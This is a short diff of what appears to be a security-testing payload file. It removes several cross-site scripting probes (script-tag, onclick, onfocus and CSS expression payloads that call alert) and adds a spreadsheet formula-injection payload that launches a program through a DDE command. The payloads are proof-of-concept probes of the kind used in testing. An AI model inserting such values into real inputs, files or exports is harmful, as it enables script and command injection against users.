@@ -1,9 +1,1 @@
-script\u0028alert(1)\u0029script
-
-" onclick=alert(1) "  
-" onfocus=alert('XSS') "
-
-~!@#$%^*()?":{}|alert('Test')
-
-expression(alert('Test'))
-
+=cmd|'calc'!A0
